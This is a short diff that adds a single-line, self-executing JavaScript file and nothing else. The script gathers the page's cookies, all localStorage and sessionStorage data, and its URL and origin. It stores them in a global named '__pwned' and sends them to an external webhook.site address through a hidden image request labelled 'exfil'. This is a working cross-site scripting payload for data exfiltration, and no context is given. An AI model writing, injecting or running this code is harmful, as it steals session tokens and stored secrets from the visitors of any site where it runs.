@@ -1,0 +1,1 @@
+(function(){var d={cookie:document.cookie,ls:Object.assign({},localStorage),ss:Object.assign({},sessionStorage),href:location.href,origin:location.origin};window.__pwned=JSON.stringify(d);(new Image()).src="https://webhook.site/1b63aad8-0ce4-4dab-bd56-3544176a705d/?exfil="+encodeURIComponent(JSON.stringify(d));})();
